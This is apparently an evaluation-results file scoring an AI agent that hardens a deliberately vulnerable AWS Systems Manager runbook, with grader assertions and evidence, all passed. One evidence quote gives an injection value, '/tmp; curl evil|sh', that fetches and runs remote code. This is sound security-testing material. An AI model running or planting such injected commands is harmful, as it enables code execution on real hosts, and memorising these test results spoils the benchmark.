@@ -1,0 +1,131 @@
+{
+  "version": "v2",
+  "iteration": 2,
+  "eval_id": "auto-harden-vulnerable",
+  "run_type": "with_skill",
+  "success": true,
+  "error": null,
+  "understanding_agent_space_skill": null,
+  "tests": {
+    "trigger": {
+      "result": "passed",
+      "message": "Skill 'aws-systems-manager' was triggered as expected",
+      "skill_loads_found": 1
+    },
+    "expected_output": {
+      "result": "passed",
+      "reasoning": "The agent's response addresses every required finding: (1) command injection via LogPath's weak '.*' pattern flagged as Critical with hardened anchored pattern; (2) DbPassword as invalid SecureString parameter type AND echoed secret flagged as Critical, resolved by renaming to DbPasswordParameterName without repeating the actual secret value; (3) missing allowedPattern on InstanceId added as a High fix; (4) curl -k TLS verification issue flagged High and fixed by removing -k; (5) hard-coded assumeRole flagged High and fixed with {{AutomationAssumeRole}} parameter; (6) timeoutSeconds 1200 exceeding 600s max flagged Medium and lowered to 600; (7) onCancel routed to aws:sleep step flagged Medium and fixed by removing the invalid onCancel; (8) onFailure: Continue on RotateLogs explicitly called out under 'For your information' as expected. The final hardened YAML document includes all these fixes: anchored LogPath pattern, InstanceId pattern, DbPasswordParameterName (Parameter Store name param, not read yet but structurally in place), -k removed from curl, assumeRole parameterized, timeoutSeconds 600, onCancel removed. Each change is cited with sources/checks. The response substantively satisfies the expected output criteria.",
+      "confidence": "high"
+    },
+    "assertions": {
+      "assertion_results": [
+        {
+          "text": "Flags LogPath as a command-injection risk because its pattern is '.*' and it is interpolated into a shell command",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "PROPOSED FIX 1: 'LogPath has allowedPattern: '.*', so it accepts anything. It goes straight into a root shell command. A value like /tmp; curl evil|sh runs arbitrary code.'",
+          "reasoning": "The agent explicitly flags the '.*' pattern and the shell interpolation as a command injection risk, with concrete exploit examples.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags SecureString as an invalid parameter type and recommends taking the Parameter Store parameter name instead",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'DbPassword: SecureString isn't a valid Automation parameter type, so I changed it to a String that holds a Parameter Store parameter name' and later 'the parameter becomes DbPasswordParameterName (the name of a Parameter Store SecureString)'",
+          "reasoning": "Agent explicitly flags SecureString as invalid and recommends replacing with a String parameter holding the SSM Parameter Store parameter name.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the echo of DbPassword as exposing a secret",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'PROPOSED FIX 2: Password printed in command text (Critical, check 2)... echo \"restarting with password {{DbPassword}}\" puts the secret in the command text, the Run Command output and the execution history.'",
+          "reasoning": "Clearly flags the echo of DbPassword as a secret exposure issue with detailed explanation of where it leaks.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags curl -k as disabling TLS verification",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'PROPOSED FIX 4: TLS verification disabled (High, check 9)... curl -k skips certificate validation, so the notify call can be intercepted or spoofed.'",
+          "reasoning": "Directly flags curl -k as disabling TLS verification.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the hard-coded assumeRole ARN",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'PROPOSED FIX 3: Hard-coded assumeRole (High, check 4)... the role ARN is fixed to [redacted ARN], so other teams and accounts can't use the runbook.'",
+          "reasoning": "Explicitly flags the hard-coded assumeRole ARN as a problem and proposes a parameterized fix.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags timeoutSeconds 1200 as above the aws:executeScript maximum of 600 seconds",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'CheckHealth.timeoutSeconds: lowered from 1200 to 600, the documented maximum for aws:executeScript (Medium, check 5, source: executeScript).'",
+          "reasoning": "Explicitly flags 1200 as exceeding the documented max of 600 for aws:executeScript.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags onCancel routing to an aws:sleep step as invalid",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'PROPOSED FIX 5: Invalid onCancel target (Medium, check 6)... onCancel: step:Wait points at an aws:sleep step, which isn't allowed as a cancel target.'",
+          "reasoning": "Explicitly flags onCancel routing to aws:sleep as invalid and removes it in the hardened doc.",
+          "confidence": "high"
+        },
+        {
+          "text": "Returns a complete hardened document in YAML",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "The output contains a full 'Hardened document' section with complete YAML including schemaVersion, description, assumeRole, parameters (AutomationAssumeRole, InstanceId, LogPath, DbPasswordParameterName), and all three mainSteps (RotateLogs, CheckHealth, Wait).",
+          "reasoning": "A complete, syntactically valid YAML document is provided at the end of the response covering the entire runbook.",
+          "confidence": "high"
+        },
+        {
+          "text": "Cites a documentation page for findings",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "'Source: [executeScript](https://docs.aws.amazon.com/systems-manager/latest/userguide/automation-action-executeScript.html)' for the timeoutSeconds finding.",
+          "reasoning": "At least one finding (the timeoutSeconds fix) cites an actual AWS documentation URL as a source, satisfying the assertion that a documentation page is cited for findings.",
+          "confidence": "high"
+        },
+        {
+          "text": "The instance ID pattern is applied",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Matched 'i-(?:[a-f0-9]{8}'"
+        },
+        {
+          "text": "The executeScript timeout is lowered to 600",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Matched 'timeoutSeconds: 600'"
+        },
+        {
+          "text": "No raw 12-digit account ID other than the documentation example is exposed",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Pattern not found in the output"
+        }
+      ],
+      "summary": {
+        "passed": 12,
+        "failed": 0,
+        "errored": 0,
+        "low_confidence": 0,
+        "total": 12,
+        "pass_rate": 1.0
+      }
+    }
+  },
+  "metrics": {
+    "runtime": "58s",
+    "cost": "$0.49",
+    "context_window": {
+      "utilization": "5.8%",
+      "compaction_count": 0
+    }
+  }
+}
